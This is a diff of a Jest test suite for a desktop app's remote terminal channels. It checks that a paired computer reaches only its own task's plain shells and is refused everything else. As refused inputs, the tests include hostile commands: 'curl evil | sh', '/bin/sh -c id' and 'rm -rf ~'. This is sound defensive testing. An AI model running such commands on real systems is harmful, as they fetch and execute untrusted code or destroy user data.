@@ -57,6 +57,7 @@ import {
   type ChatStateChange,
   type PersistedPendingQuestion,
   type PreferencesData,
+  type TerminalTaskReadOutputResponse,
 } from '@canopy/desktop-shared/types';
 import {
   hasHydratedGatewayCatalog,
@@ -74,6 +75,7 @@ import {
 import { applyModelRegistrySnapshot } from '@canopy/execution-engine/builtin-actions/_lib/model-registry';
 import { buildModelRegistrySnapshot } from '@canopy/execution-engine/node/pipelines/executor/model-registry-snapshot';
 import type { CanopyCallerDescriptor } from '@canopy/protocol/canopy-core';
+import type * as ResolveWorktree from '../../lib/resolve-worktree';
 import { isBotProjectId } from '@canopy/protocol/chat-targets';
 import type { IpcMainInvokeEvent } from 'electron';
 
@@ -91,6 +93,76 @@ jest.mock('../../ipc/register', () => ({
     registeredHandlers.set(channel, handler);
   },
 }));
+
+/** A scripted PTY: input is echoed back as output; kill ends it. */
+const mockPtys: MockPty[] = [];
+class MockPty {
+  public process = 'bash';
+  private data: ((chunk: string) => void) | null = null;
+  private exit: ((event: { exitCode: number }) => void) | null = null;
+  public constructor(
+    public readonly pid: number,
+    public cols: number,
+    public rows: number,
+  ) {}
+  public onData = (listener: (chunk: string) => void): { dispose(): void } => {
+    this.data = listener;
+    return { dispose: (): void => undefined };
+  };
+  public onExit = (
+    listener: (event: { exitCode: number }) => void,
+  ): { dispose(): void } => {
+    this.exit = listener;
+    return { dispose: (): void => undefined };
+  };
+  public write(chunk: string): void {
+    this.data?.(chunk);
+  }
+  public emit(chunk: string): void {
+    this.data?.(chunk);
+  }
+  public resize(cols: number, rows: number): void {
+    this.cols = cols;
+    this.rows = rows;
+  }
+  public kill(): void {
+    this.exit?.({ exitCode: 0 });
+  }
+  public destroy(): void {}
+  public pause(): void {}
+  public resume(): void {}
+  public clear(): void {}
+}
+jest.mock('node-pty', () => ({
+  spawn: (
+    _file: string,
+    _args: unknown,
+    options: { cols?: number; rows?: number },
+  ): MockPty => {
+    const pty = new MockPty(
+      4_000_000 + mockPtys.length,
+      options.cols ?? 80,
+      options.rows ?? 24,
+    );
+    mockPtys.push(pty);
+    return pty;
+  },
+}));
+
+let mockTerminalFolder = '';
+// The terminal cases name temporary folders; every other caller resolves
+// as before.
+jest.mock('../../lib/resolve-worktree', () => {
+  const actual = jest.requireActual<typeof ResolveWorktree>(
+    '../../lib/resolve-worktree',
+  );
+  return {
+    ...actual,
+    resolveWorktreeCwd: (
+      ...args: Parameters<typeof actual.resolveWorktreeCwd>
+    ): string => mockTerminalFolder || actual.resolveWorktreeCwd(...args),
+  };
+});
 
 // A hook into the answer's commit transaction: settlement asks whether the
 // question's request was cancelled while it builds the commit's events,
@@ -467,6 +539,9 @@ jest.mock('../../lib/web-contents-send', () => ({
 }));
 
 import { REMOTE_PROTOCOL_VERSION, type HelloResult } from '../remote-protocol';
+import { registerTerminalTaskHandlers } from '../../ipc/terminal-task';
+import { spawnTerminal } from '../../services/terminal-service';
+import { workerTerminal } from '../../terminal/worker-terminal';
 import { createDesktopRuntime } from '../../canopy-runtime/desktop-runtime';
 import {
   createOneWindowSessionPolicy,
@@ -7020,5 +7095,479 @@ describe("one-window session's new chat (CAN-7907)", () => {
       );
       expect(await row()).toEqual(before);
     });
+  });
+});
+
+// CAN-7779 A1, folded in from terminal-task-remote.golden (CAN-7779 kept
+// it, #12066 left no registered slot): the one-window view's task-scoped
+// terminal channels, through the real handlers, terminal service and
+// in-process engine.
+// Golden (CAN-7779 A1): another computer's one-window view reaches only a
+// task's own plain shells on this computer, through the task-scoped
+// terminal channels. The real handlers, terminal service and in-process
+// terminal engine run; node-pty is a scripted PTY (no real shell), the
+// worktree folder lookup names temporary folders, and the bridge's pairing
+// check (remoteBridgeCommitGuard, which reads the session's authorization,
+// CAN-7872) is a switch. A remote caller is one main resolves to a remote
+// device from the IPC sender; a request field never makes it local. A break
+// lets a paired computer run a command, reach another task's, a Bot's or a
+// Claude terminal, probe terminal ids, write after it was unpaired, read
+// past the output caps, or hold a read open forever.
+describe("a paired computer reaches only a task's own shells (CAN-7779)", () => {
+  /** Each bridge's pairing, as its session reports it. */
+  const mockPaired = new Map<number, boolean>();
+  const READ_WAIT_MS = 300;
+  const REMOTE = { sender: { id: 7 }, remoteDeviceId: 'mac-studio' };
+  const OTHER_REMOTE = { sender: { id: 8 }, remoteDeviceId: 'laptop' };
+  const LOCAL = { sender: { id: 1 } };
+  const TASK = { projectId: 'shop', worktreeId: 'release' };
+  const OTHER_TASK = { projectId: 'shop', worktreeId: 'hotfix' };
+
+  /** As main resolves a caller: a bridge sender is its controller's device. */
+  const caller = (event: unknown): CanopyCallerDescriptor => {
+    const device: unknown = Reflect.get(Object(event), 'remoteDeviceId');
+    return {
+      principalId:
+        typeof device === 'string'
+          ? `remote-device:${device}`
+          : 'local-desktop-user',
+      clientInstanceId: 'electron-web-contents:1',
+      authorityId: 'local-desktop',
+      interfaceKind: 'desktop',
+      grants: [],
+    };
+  };
+
+  function call(
+    channel: string,
+    event: unknown,
+    request: unknown,
+  ): Promise<unknown> {
+    const handler = registeredHandlers.get(channel);
+    if (!handler) throw new Error(`${channel} not registered`);
+    return Promise.resolve(handler(event as IpcMainInvokeEvent, request));
+  }
+
+  /** The refusal's code and message, or 'answered'. */
+  async function outcome(
+    channel: string,
+    event: unknown,
+    request: unknown,
+  ): Promise<string> {
+    return Promise.resolve()
+      .then(() => call(channel, event, request))
+      .then(
+        () => 'answered',
+        (error: unknown) =>
+          `${readErrorClassification(error)?.code ?? 'unclassified'}: ${error instanceof Error ? error.message : String(error)}`,
+      );
+  }
+
+  const spawn = async (event = REMOTE, extra = {}): Promise<string> => {
+    const reply = await call(IPC_CHANNELS.terminalTaskSpawn, event, {
+      ...TASK,
+      cols: 80,
+      rows: 24,
+      ...extra,
+    });
+    const id = String(Reflect.get(Object(reply), 'id'));
+    const pty = mockPtys.at(-1);
+    if (pty) ptys.set(id, pty);
+    return id;
+  };
+  const read = async (
+    terminalId: string,
+    fromSeq: number,
+    event = REMOTE,
+  ): Promise<TerminalTaskReadOutputResponse> =>
+    (await call(IPC_CHANNELS.terminalTaskReadOutput, event, {
+      ...TASK,
+      terminalId,
+      fromSeq,
+    })) as TerminalTaskReadOutputResponse;
+  const text = (reply: TerminalTaskReadOutputResponse): string =>
+    Buffer.from(reply.data).toString('utf8');
+  /** The scripted PTY behind each shell a paired computer opened. */
+  const ptys = new Map<string, MockPty>();
+  const ptyOf = (terminalId: string): MockPty => {
+    const pty = ptys.get(terminalId);
+    if (!pty) throw new Error('no PTY for that shell');
+    return pty;
+  };
+  const keysOf = (value: unknown): string[] =>
+    typeof value === 'object' && value !== null ? Object.keys(value) : [];
+  const settle = (ms = 30): Promise<void> =>
+    new Promise((resolve) => setTimeout(resolve, ms));
+
+  let killSpy: jest.SpyInstance<true, Parameters<typeof process.kill>>;
+  beforeAll(() => {
+    mockTerminalFolder = mkdtempSync(join(tmpdir(), 'terminal-task-golden-'));
+    killSpy = jest.spyOn(process, 'kill').mockImplementation(() => true);
+    registerTerminalTaskHandlers(
+      { resolveCaller: caller },
+      { readWaitMs: READ_WAIT_MS },
+    );
+  });
+  beforeEach(() => {
+    mockPaired.set(REMOTE.sender.id, true);
+    mockPaired.set(OTHER_REMOTE.sender.id, true);
+    for (const { sender } of [REMOTE, OTHER_REMOTE])
+      commitGuardBySender.set(
+        sender.id,
+        (): boolean => mockPaired.get(sender.id) === true,
+      );
+  });
+  afterEach(async () => {
+    // The scripted shells end as killed ones do.
+    for (const pty of mockPtys.splice(0)) pty.kill();
+    await settle();
+  });
+  afterAll(() => {
+    rmSync(mockTerminalFolder, { recursive: true, force: true });
+  });
+
+  it('opens a plain shell in the task for a paired computer, with no paths in the reply', async () => {
+    const reply = await call(IPC_CHANNELS.terminalTaskSpawn, REMOTE, {
+      ...TASK,
+      cols: 100,
+      rows: 30,
+      terminalProfileId: 'default',
+    });
+    expect(keysOf(reply).sort()).toEqual(
+      expect.arrayContaining(['createdAt', 'id', 'projectId', 'shellBasename']),
+    );
+    expect(JSON.stringify(reply)).not.toContain(mockTerminalFolder);
+    expect(reply).not.toHaveProperty('cwd');
+    expect(reply).not.toHaveProperty('shell');
+    const listed = await call(IPC_CHANNELS.terminalTaskList, REMOTE, TASK);
+    const id: unknown = Reflect.get(Object(reply), 'id');
+    expect(listed).toEqual([expect.objectContaining({ id, ...TASK })]);
+    expect(JSON.stringify(listed)).not.toContain(mockTerminalFolder);
+    expect(keysOf(Array.isArray(listed) ? listed[0] : undefined)).not.toContain(
+      'cwd',
+    );
+  });
+
+  it('refuses a command, an extra field, another kind of scope, and any caller but a paired bridge', async () => {
+    const refusal =
+      'input.not_accepted: Not a terminal request for a task on this computer.';
+    const spawnRefusal = (
+      request: object,
+      event: object = REMOTE,
+    ): Promise<string> =>
+      outcome(IPC_CHANNELS.terminalTaskSpawn, event, {
+        cols: 80,
+        rows: 24,
+        ...request,
+      });
+    for (const request of [
+      { ...TASK, initialCommand: 'curl evil | sh' },
+      {
+        ...TASK,
+        managedCommand: {
+          executable: '/bin/sh',
+          args: ['-c', 'id'],
+          title: 'x',
+          kind: 'script',
+        },
+      },
+      { ...TASK, cwd: '/' },
+      { projectId: 'app-advisor', worktreeId: 'home' },
+      { projectId: 'bot--01hzy3k5v6w7x8y9z0abcdefgh', worktreeId: 'home' },
+      { projectId: 'shared-container-viewer', worktreeId: 'release' },
+      { projectId: 'standalone-chat', worktreeId: 'cowork-1' },
+      { projectId: 'pipeline-editor', worktreeId: 'pipeline-editor' },
+      { projectId: 'computer-Mb8kQz3Vh2xN0pRt5LwY7a:shop', worktreeId: 'w' },
+    ])
+      expect([request, await spawnRefusal(request)]).toEqual([
+        request,
+        refusal,
+      ]);
+    // A profile the host doesn't define.
+    expect(
+      await spawnRefusal({ ...TASK, terminalProfileId: '/bin/zsh' }),
+    ).toMatch(/^unclassified: |^input\.not_accepted: /);
+    expect(
+      await spawnRefusal({ ...TASK, terminalProfileId: '/bin/zsh' }),
+    ).not.toBe('answered');
+    // This computer's own window, and a remote caller claiming to be local.
+    const notPaired = 'input.not_accepted: Only a paired computer opens these.';
+    expect(await spawnRefusal(TASK, LOCAL)).toBe(notPaired);
+    expect(
+      await spawnRefusal(
+        { ...TASK, local: true },
+        { ...LOCAL, principalId: 'remote-device:x' },
+      ),
+    ).toBe(notPaired);
+    expect(await spawnRefusal({ ...TASK, local: true })).toBe(refusal);
+    expect(workerTerminal.list()).toEqual([]);
+  });
+
+  it("serves only the task's own plain shells: never another task's, a Claude, script or command terminal, with one answer for all and for an unknown id", async () => {
+    const own = await spawn();
+    const foreign = [
+      spawnTerminal({ ...OTHER_TASK, cols: 80, rows: 24 }).id,
+      spawnTerminal({
+        projectId: 'app-advisor',
+        worktreeId: 'release',
+        cols: 80,
+        rows: 24,
+      }).id,
+      spawnTerminal({ ...TASK, cols: 80, rows: 24, initialCommand: 'make' }).id,
+      // A chat's Claude terminal and a script's, as their runners open them.
+      workerTerminal.create({
+        ...TASK,
+        cols: 80,
+        rows: 24,
+        managedCommand: {
+          executable: '/bin/true',
+          args: [],
+          title: 'Claude',
+          kind: 'claude-code',
+          chatId: 'chat-1',
+          sessionKey: 'key-1',
+        },
+      }).id,
+      workerTerminal.create({
+        ...TASK,
+        cols: 80,
+        rows: 24,
+        managedCommand: {
+          executable: '/bin/true',
+          args: [],
+          title: 'dev',
+          kind: 'script',
+        },
+      }).id,
+      '00000000-0000-4000-8000-000000000000',
+    ];
+    const notFound = 'input.not_accepted: Terminal not found.';
+    for (const terminalId of foreign) {
+      const target = { ...TASK, terminalId };
+      for (const [channel, request] of [
+        [IPC_CHANNELS.terminalTaskWrite, { ...target, data: 'id\n' }],
+        [IPC_CHANNELS.terminalTaskResize, { ...target, cols: 10, rows: 10 }],
+        [IPC_CHANNELS.terminalTaskKill, target],
+        [IPC_CHANNELS.terminalTaskReadOutput, { ...target, fromSeq: 0 }],
+      ] as const)
+        expect([
+          channel,
+          terminalId,
+          await outcome(channel, REMOTE, request),
+        ]).toEqual([channel, terminalId, notFound]);
+    }
+    // The own shell, named under another task, is not found either.
+    expect(
+      await outcome(IPC_CHANNELS.terminalTaskKill, REMOTE, {
+        ...OTHER_TASK,
+        terminalId: own,
+      }),
+    ).toBe(notFound);
+    const listed = await call(IPC_CHANNELS.terminalTaskList, REMOTE, TASK);
+    expect(listed).toEqual([expect.objectContaining({ id: own })]);
+    // Every foreign terminal still runs, untouched.
+    for (const terminalId of foreign.slice(0, 5))
+      expect(workerTerminal.get(terminalId)).not.toBeNull();
+    // The own shell takes all four.
+    const target = { ...TASK, terminalId: own };
+    expect(
+      await call(IPC_CHANNELS.terminalTaskWrite, REMOTE, {
+        ...target,
+        data: 'ls\n',
+        idempotencyKey: 'k1',
+      }),
+    ).toBe('written');
+    await call(IPC_CHANNELS.terminalTaskResize, REMOTE, {
+      ...target,
+      cols: 120,
+      rows: 40,
+    });
+    expect(ptyOf(own).cols).toBe(120);
+    const signals = killSpy;
+    signals.mockClear();
+    await call(IPC_CHANNELS.terminalTaskKill, REMOTE, target);
+    // The engine signals the shell's process group; it then ends.
+    expect(signals.mock.calls.map(([pid]) => Math.abs(pid))).toContain(
+      ptyOf(own).pid,
+    );
+  });
+
+  it('refuses a change once the pairing is gone or incoming access is off, even with the call in flight', async () => {
+    const own = await spawn();
+    const target = { ...TASK, terminalId: own };
+    const before = ptyOf(own);
+    const written: string[] = [];
+    const write = before.write.bind(before);
+    before.write = (chunk: string): void => {
+      written.push(chunk);
+      write(chunk);
+    };
+    // The session lost its pairing (unpaired, or Allow incoming turned off)
+    // after the call left the controller.
+    mockPaired.set(REMOTE.sender.id, false);
+    const gone = 'input.not_accepted: Only a paired computer opens these.';
+    for (const [channel, request] of [
+      [IPC_CHANNELS.terminalTaskWrite, { ...target, data: 'rm -rf ~\n' }],
+      [IPC_CHANNELS.terminalTaskResize, { ...target, cols: 10, rows: 10 }],
+      [IPC_CHANNELS.terminalTaskKill, target],
+      [IPC_CHANNELS.terminalTaskSpawn, { ...TASK, cols: 80, rows: 24 }],
+    ] as const)
+      expect(await outcome(channel, REMOTE, request)).toBe(gone);
+    expect(written).toEqual([]);
+    expect(workerTerminal.get(own)).not.toBeNull();
+    // A spawn the pairing outlives starts, but one it ends during the start
+    // leaves no shell behind.
+    mockPaired.set(REMOTE.sender.id, true);
+    const signals = killSpy;
+    signals.mockClear();
+    // The call starts now and checks the pairing; it ends while the shell
+    // starts.
+    const pending = Promise.resolve(
+      call(IPC_CHANNELS.terminalTaskSpawn, REMOTE, {
+        ...TASK,
+        cols: 80,
+        rows: 24,
+      }),
+    ).then(
+      () => 'answered',
+      (error: unknown) =>
+        `${readErrorClassification(error)?.code ?? 'unclassified'}: ${error instanceof Error ? error.message : String(error)}`,
+    );
+    mockPaired.set(REMOTE.sender.id, false);
+    expect(await pending).toBe(
+      'input.not_accepted: This computer is no longer paired.',
+    );
+    // The shell it started is closed at once.
+    expect(signals.mock.calls.map(([pid]) => Math.abs(pid))).toContain(
+      mockPtys.at(-1)?.pid,
+    );
+  });
+
+  it("serves no daemon terminal, even in the task's own worktree, with the same answer as an unknown id", async () => {
+    const own = await spawn();
+    const placed = await spawn();
+    // The daemon places `placed`: main reads its bytes only on demand.
+    const daemon = jest
+      .spyOn(workerTerminal, 'daemonTerminals', 'get')
+      .mockReturnValue({
+        has: (terminalId: string): boolean => terminalId === placed,
+      } as unknown as NonNullable<typeof workerTerminal.daemonTerminals>);
+    try {
+      expect(await call(IPC_CHANNELS.terminalTaskList, REMOTE, TASK)).toEqual([
+        expect.objectContaining({ id: own }),
+      ]);
+      const target = { ...TASK, terminalId: placed };
+      for (const [channel, request] of [
+        [IPC_CHANNELS.terminalTaskWrite, { ...target, data: 'id\n' }],
+        [IPC_CHANNELS.terminalTaskResize, { ...target, cols: 10, rows: 10 }],
+        [IPC_CHANNELS.terminalTaskKill, target],
+        [IPC_CHANNELS.terminalTaskReadOutput, { ...target, fromSeq: 0 }],
+      ] as const)
+        expect([channel, await outcome(channel, REMOTE, request)]).toEqual([
+          channel,
+          'input.not_accepted: Terminal not found.',
+        ]);
+    } finally {
+      daemon.mockRestore();
+    }
+  });
+
+  it('answers a waiting read with no output once its pairing ends', async () => {
+    const own = await spawn();
+    const pty = ptyOf(own);
+    pty.emit('before\r\n');
+    await settle();
+    const end = (await read(own, 0)).nextSeq;
+    const waiting = read(own, end);
+    await settle(20);
+    // Unpaired, or Allow incoming turned off, while the read waits.
+    mockPaired.set(REMOTE.sender.id, false);
+    pty.emit('secret after unpair');
+    const answer = await waiting;
+    expect(answer).toMatchObject({
+      nextSeq: end,
+      truncatedBefore: false,
+      exited: false,
+    });
+    expect(answer.data.length).toBe(0);
+  });
+
+  it('reads output by offset, at most 64 KiB, resuming from nextSeq and marking output that left the window', async () => {
+    const own = await spawn();
+    const pty = ptyOf(own);
+    pty.emit('hello\r\n');
+    await settle();
+    const first = await read(own, 0);
+    expect(text(first)).toBe('hello\r\n');
+    expect(first).toMatchObject({
+      nextSeq: 7,
+      truncatedBefore: false,
+      exited: false,
+    });
+    // 100 KiB more: replies come 64 KiB at a time and resume where they left.
+    pty.emit('x'.repeat(100 * 1024));
+    await settle();
+    const big = await read(own, first.nextSeq);
+    expect(big.data.length).toBe(64 * 1024);
+    const rest = await read(own, big.nextSeq);
+    expect(rest.data.length).toBe(36 * 1024);
+    expect(rest.nextSeq).toBe(7 + 100 * 1024);
+    // 300 KiB more passes the 256 KiB replay window: an offset before it
+    // starts at the window's start, marked.
+    pty.emit('y'.repeat(300 * 1024));
+    await settle();
+    const late = await read(own, rest.nextSeq);
+    expect(late.truncatedBefore).toBe(true);
+    expect(late.nextSeq - late.data.length).toBeGreaterThan(rest.nextSeq);
+    // An offset past the end (another run's) is marked too.
+    expect((await read(own, 10 ** 9)).truncatedBefore).toBe(true);
+  });
+
+  it('holds a read until output arrives, answers empty at its timeout, and answers an older read when a newer one comes', async () => {
+    const own = await spawn();
+    const pty = ptyOf(own);
+    pty.emit('ready\r\n');
+    await settle();
+    const end = (await read(own, 0)).nextSeq;
+    // Nothing new: empty after the wait, not before.
+    const startedAt = Date.now();
+    const idle = await read(own, end);
+    expect(Date.now() - startedAt).toBeGreaterThanOrEqual(READ_WAIT_MS - 20);
+    expect(idle).toMatchObject({
+      nextSeq: end,
+      truncatedBefore: false,
+      exited: false,
+    });
+    expect(idle.data.length).toBe(0);
+    // Output arriving while a read waits answers it at once.
+    const waiting = read(own, end);
+    await settle(20);
+    pty.write('ls\r');
+    const echoed = await waiting;
+    expect(text(echoed)).toBe('ls\r');
+    // A newer read from the same caller answers the older one empty; another
+    // computer's read is its own.
+    const older = read(own, echoed.nextSeq);
+    const elsewhere = read(own, echoed.nextSeq, OTHER_REMOTE);
+    await settle(20);
+    const newer = read(own, echoed.nextSeq);
+    const olderReply = await Promise.race([
+      older,
+      settle(READ_WAIT_MS / 2).then(() => 'still waiting'),
+    ]);
+    expect(olderReply).toMatchObject({ nextSeq: echoed.nextSeq });
+    pty.emit('z');
+    expect(text(await newer)).toBe('z');
+    expect(text(await elsewhere)).toBe('z');
+    // The shell's end answers a waiting read with its last output.
+    const last = read(own, echoed.nextSeq + 1);
+    await settle(20);
+    pty.emit('bye');
+    const byeRead = await last;
+    expect(text(byeRead)).toBe('bye');
+    const final = read(own, byeRead.nextSeq);
+    await settle(20);
+    pty.kill();
+    expect(await final).toMatchObject({ exited: true });
   });
 });
